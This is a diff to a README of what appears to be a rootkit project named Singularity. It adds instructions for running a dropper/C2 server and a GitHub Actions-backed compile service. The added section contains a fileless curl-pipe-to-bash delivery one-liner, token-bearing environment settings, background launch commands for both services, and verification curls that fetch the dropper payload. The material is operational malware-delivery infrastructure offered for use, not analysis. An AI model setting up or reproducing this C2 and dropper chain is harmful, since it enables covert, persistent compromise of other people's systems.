@@ -133,6 +133,72 @@ That's it. The module automatically:
 
 **Test in a VM first - cannot be removed without restarting**
 
+## Server Setup (Dropper + Compile Service)
+
+The fileless one-liner (`curl .../drop.sh/<token> | bash`) needs two Python
+services running from the repository root: the compile service on port `8099`
+and the dropper/C2 server on port `8453`.
+
+### Compile service
+
+Required environment:
+
+| Variable | Purpose |
+|----------|---------|
+| `CS_TOKEN` | Client `X-Token` shared secret |
+| `CS_CI_TOKEN` | GitHub Actions callback token |
+| `GH_REPO` | `tabitob/Singularity` |
+| `GH_TOKEN` | GitHub token with `actions:write/read` and `contents:read` |
+| `CS_PUBLIC_URL` | Public compile-service URL passed to the workflow |
+| `CS_BIND` / `CS_PORT` | Bind address and port (defaults `0.0.0.0:8099`) |
+
+```bash
+CS_TOKEN=<client-token> CS_CI_TOKEN=<ci-token> \
+GH_REPO=tabitob/Singularity GH_TOKEN=<github-token> \
+CS_PUBLIC_URL=http://<server-ip>:8099 \
+python3 server/compile_service.py
+```
+
+### Dropper server
+
+```bash
+TOKEN=<client-token> CS_URL=http://<server-ip>:8099 \
+CS_TOKEN=<client-token> PUBLIC_URL=http://<server-ip>:8453 \
+PORT=8453 BIND=0.0.0.0 \
+python3 server/dropper_server.py
+```
+
+### Background start (this lab host)
+
+The lab keeps secrets outside the repository in
+`/home/user/maldev/.singularity-compile.env` and
+`/home/user/maldev/.singularity-dropper.env`:
+
+```bash
+cd /home/user/maldev/singularity
+
+nohup bash -c 'set -a; . /home/user/maldev/.singularity-compile.env; set +a; \
+  exec python3 server/compile_service.py' \
+  >/tmp/singularity-compile.log 2>&1 &
+
+nohup bash -c 'set -a; . /home/user/maldev/.singularity-dropper.env; set +a; \
+  exec python3 server/dropper_server.py' \
+  >/tmp/singularity-dropper.log 2>&1 &
+```
+
+Verify both listeners and the dropper response:
+
+```bash
+ss -ltnp | grep -E ':(8099|8453)\b'
+TOKEN=$(cat /home/user/maldev/.singularity-client-token)
+curl -sS -H "X-Token: $TOKEN" http://127.0.0.1:8099/info
+curl -sS "http://127.0.0.1:8453/drop.sh/$TOKEN" | head -5
+```
+
+Logs: `/tmp/singularity-compile.log` and `/tmp/singularity-dropper.log`.
+Stop with `pkill -f 'server/compile_service.py'` and
+`pkill -f 'server/dropper_server.py'`.
+
 ## Configuration
 
 ### Build Configuration via `config.mk`
